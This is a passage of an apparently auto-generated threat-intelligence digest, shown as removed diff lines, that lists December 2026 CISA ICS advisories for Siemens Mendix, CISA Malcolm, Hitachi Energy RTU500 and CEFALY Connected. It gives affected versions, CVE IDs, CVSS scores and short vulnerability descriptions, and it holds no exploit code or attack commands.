-  - Summary: View CSAF Summary Mendix OIDC Provider contains a token verification vulnerability that could allow an remote attack to hijack an Account. Siemens has released new versions for the affected products and recommends to update to the latest versions. The following versions of Siemens Mendix OIDC Provider are affected: Mendix OIDC Provider (Mendix 10 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 11 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 9 compatible) vers:intdot/<4.3.0 (CVE-2026-124981) CVSS Vendor Equipment v3 8.7 Siemens Mendix OIDC Provider (Mendix 10 compatible) 1 Vulnerability Improper Verification of Cryptographic Signature Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-124981 Affected versions of the module do not properly validate the integrity of JWTs submitted to the OIDC Provider Tok
-
-### Cluster 69385e250b — score 14
-
-- Title: CISA Malcolm
-- Source: CISA Advisories (government_authoritative)
-- Published: 2026-12-08T12:00:00+00:00
-- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-02
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559
-
-#### Cluster taxonomy (union across members)
-- affected_industries: critical_infrastructure
-- cve_ids: CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- affected_industries: critical_infrastructure
-- cve_ids: CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to read and write data, bypass login requirements, inject fabricated indicators, leak exception detail, or execute scripts. The following versions of CISA Malcolm are affected: Malcolm <=v26.10.0 (CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559, CVE-2026-133567, CVE-2026-134586, CVE-2026-134901, CVE-2026-140180, CVE-2026-140264) CVSS Vendor Equipment v3 9.3 CISA Malcolm 7 Vulnerabilities Generation of Error Message Containing Sensitive Information, Unintended Proxy or Intermediary ('Confused Deputy'), Improper Certificate Validation, Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting'), Missing Authentication for Critical Function, Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal'), Incorrect Authorization Background Critical Infrastructure Sectors: Energy, Information Technology, Water and Wastewater Sys
-```
-
-#### Corroborating sources (1)
-
-- **CISA Advisories** (government_authoritative)
-  - Title: CISA Malcolm
-  - Published: 2026-12-08T12:00:00+00:00
-  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-02
-  - Summary: View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to read and write data, bypass login requirements, inject fabricated indicators, leak exception detail, or execute scripts. The following versions of CISA Malcolm are affected: Malcolm <=v26.10.0 (CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559, CVE-2026-133567, CVE-2026-134586, CVE-2026-134901, CVE-2026-140180, CVE-2026-140264) CVSS Vendor Equipment v3 9.3 CISA Malcolm 7 Vulnerabilities Generation of Error Message Containing Sensitive Information, Unintended Proxy or Intermediary ('Confused Deputy'), Improper Certificate Validation, Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting'), Missing Authentication for Critical Function, Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal'), Incorrect Authorization Background Critical Infrastructure Sectors: Energy, Information Technology, Water and Wastewater Sys
-
-### Cluster 6f1681434b — score 14
-
-- Title: Hitachi Energy RTU500 series CMU
-- Source: CISA Advisories (government_authoritative)
-- Published: 2026-12-08T12:00:00+00:00
-- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-03
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-118370, CVE-2026-13137, CVE-2026-14569, CVE-2026-77214, CVE-2026-86143
-
-#### Cluster taxonomy (union across members)
-- affected_industries: critical_infrastructure
-- cve_ids: CVE-2026-118370, CVE-2026-13137, CVE-2026-14569, CVE-2026-77214, CVE-2026-86143
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- affected_industries: critical_infrastructure
-- cve_ids: CVE-2026-118370, CVE-2026-77214, CVE-2026-14569, CVE-2026-13137, CVE-2026-86143
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-View CSAF Summary Hitachi Energy is aware of vulnerabilities that affect RTU500 product versions listed in this document. These vulnerabilities if exploited can have impact on confidentiality, integrity and availability of the product. Please refer to the Recommended Immediate Actions for information about the mitigation/remediation. The following versions of Hitachi Energy RTU500 series CMU are affected: RTU500 series CMU Firmware vers:RTU500_series_CMU_Firmware/>=13.5.1|<=13.5.4, vers:RTU500_series_CMU_Firmware/>=13.6.1|<=13.6.3, vers:RTU500_series_CMU_Firmware/>=13.7.1|<=13.7.8, 13.8.1, vers:RTU500_series_CMU_Firmware/>=13.8.1|<=13.8.2, 13.9.1, vers:RTU500_series_CMU_Firmware/>=12.7.1|<=12.7.8, 13.8.2, 12.7.9, 13.9.2, 13.8.3 (CVE-2026-118370, CVE-2026-77214, CVE-2026-14569, CVE-2026-13137, CVE-2026-86143, CVE-2026-86139, CVE-2026-102633, CVE-2026-41080, CVE-2026-72522, CVE-2026-45186, CVE-2026-117610, CVE-2026-115506, CVE-2026-86138, CVE-2026-66046, CVE-2026-113351, CVE-2026-10765,
-```
-
-#### Corroborating sources (1)
-
-- **CISA Advisories** (government_authoritative)
-  - Title: Hitachi Energy RTU500 series CMU
-  - Published: 2026-12-08T12:00:00+00:00
-  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-03
-  - Summary: View CSAF Summary Hitachi Energy is aware of vulnerabilities that affect RTU500 product versions listed in this document. These vulnerabilities if exploited can have impact on confidentiality, integrity and availability of the product. Please refer to the Recommended Immediate Actions for information about the mitigation/remediation. The following versions of Hitachi Energy RTU500 series CMU are affected: RTU500 series CMU Firmware vers:RTU500_series_CMU_Firmware/>=13.5.1|<=13.5.4, vers:RTU500_series_CMU_Firmware/>=13.6.1|<=13.6.3, vers:RTU500_series_CMU_Firmware/>=13.7.1|<=13.7.8, 13.8.1, vers:RTU500_series_CMU_Firmware/>=13.8.1|<=13.8.2, 13.9.1, vers:RTU500_series_CMU_Firmware/>=12.7.1|<=12.7.8, 13.8.2, 12.7.9, 13.9.2, 13.8.3 (CVE-2026-118370, CVE-2026-77214, CVE-2026-14569, CVE-2026-13137, CVE-2026-86143, CVE-2026-86139, CVE-2026-102633, CVE-2026-41080, CVE-2026-72522, CVE-2026-45186, CVE-2026-117610, CVE-2026-115506, CVE-2026-86138, CVE-2026-66046, CVE-2026-113351, CVE-2026-10765,
-
-### Cluster e79d60da46 — score 14
-
-- Title: CEFALY Connected
-- Source: CISA Advisories (government_authoritative)
-- Published: 2026-12-08T12:00:00+00:00
-- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-01
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-3414
-
-#### Cluster taxonomy (union across members)
-- affected_industries: critical_infrastructure, healthcare
-- cve_ids: CVE-2026-3414
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- affected_industries: healthcare, critical_infrastructure
-- cve_ids: CVE-2026-3414
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to either take control of the active connection or impersonate a legitimate device. The following versions of CEFALY Connected are affected: Connected vers:all/* (CVE-2026-3414) CVSS Vendor Equipment v3 8.1 CEFALY Connected 1 Vulnerability Use of Hard-coded Credentials Background Critical Infrastructure Sectors: Healthcare and Public Health Countries/Areas Deployed: North America, Europe, Australia Company Headquarters Location: Belgium Vulnerabilities CVE-2026-3414 CEFALY Connected uses a 6-digit Bluetooth pairing PIN that is unique to each device but does not change between pairing sessions. Under certain conditions, this could allow an unauthorized person nearby to interfere with communication between the device and the companion app. Read More 1 Affected Product CEFALY Connected vers:all/* Product Status: known_affected Remediations Vendor fix CEFALY has initiated a field action and distributed
-```
-
-#### Corroborating sources (1)
-
-- **CISA Advisories** (government_authoritative)
-  - Title: CEFALY Connected
-  - Published: 2026-12-08T12:00:00+00:00
-  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-01
-  - Summary: View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to either take control of the active connection or impersonate a legitimate device. The following versions of CEFALY Connected are affected: Connected vers:all/* (CVE-2026-3414) CVSS Vendor Equipment v3 8.1 CEFALY Connected 1 Vulnerability Use of Hard-coded Credentials Background Critical Infrastructure Sectors: Healthcare and Public Health Countries/Areas Deployed: North America, Europe, Australia Company Headquarters Location: Belgium Vulnerabilities CVE-2026-3414 CEFALY Connected uses a 6-digit Bluetooth pairing PIN that is unique to each device but does not change between pairing sessions. Under certain conditions, this could allow an unauthorized person nearby to interfere with communication between the device and the companion app. Read More 1 Affected Product CEFALY Connected vers:all/* Product Status: known_affected Remediations Vendor fix CEFALY has initiated a field action and distributed
-
-### Cluster b890778327 — score 14
-
-- Title: Siemens Mendix Runtime
-- Source: CISA Advisories (government_authoritative)
-- Published: 2026-12-08T12:00:00+00:00
-- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-09
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-135278
-
-#### Cluster taxonomy (union across members)
-- affected_industries: critical_infrastructure, manufacturing_industrial
-- cve_ids: CVE-2026-135278
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- affected_industries: critical_infrastructure, manufacturing_industrial
-- cve_ids: CVE-2026-135278
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-View CSAF Summary The products listed below contain a session management vulnerability that could allow a deactivated user to continue using an existing session to access and modify data within their previously granted permissions. Siemens has released new versions for several affected products and recommends to update to the latest versions. Siemens is preparing further fixes and recommends mitigations for products where fixes are not or not yet available. The following versions of Siemens Mendix Runtime are affected: Mendix Runtime V10 vers:all/* (CVE-2026-135278) Mendix Runtime V11 vers:intdot/<11.17.0 (CVE-2026-135278) Mendix Runtime V11.12 vers:intdot/<11.12.9 (CVE-2026-135278) Mendix Runtime V11.6 vers:all/* (CVE-2026-135278) Mendix Runtime V9 vers:intdot/<9.24.45 (CVE-2026-135278) CVSS Vendor Equipment v3 5.4 Siemens Mendix Runtime V10 1 Vulnerability Insufficient Session Expiration Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deploy
-```
-
-#### Corroborating sources (1)
-
-- **CISA Advisories** (government_authoritative)
-  - Title: Siemens Mendix Runtime
-  - Published: 2026-12-08T12:00:00+00:00
-  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-09
-  - Summary: View CSAF Summary The products listed below contain a session management vulnerability that could allow a deactivated user to continue using an existing session to access and modify data within their previously granted permissions. Siemens has released new versions for several affected products and recommends to update to the latest versions. Siemens is preparing further fixes and recommends mitigations for products where fixes are not or not yet available. The following versions of Siemens Mendix Runtime are affected: Mendix Runtime V10 vers:all/* (CVE-2026-135278) Mendix Runtime V11 vers:intdot/<11.17.0 (CVE-2026-135278) Mendix Runtime V11.12 vers:intdot/<11.12.9 (CVE-2026-135278) Mendix Runtime V11.6 vers:all/* (CVE-2026-135278) Mendix Runtime V9 vers:intdot/<9.24.45 (CVE-2026-135278) CVSS Vendor Equipment v3 5.4 Siemens Mendix Runtime V10 1 Vulnerability Insufficient Session Expiration Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deploy
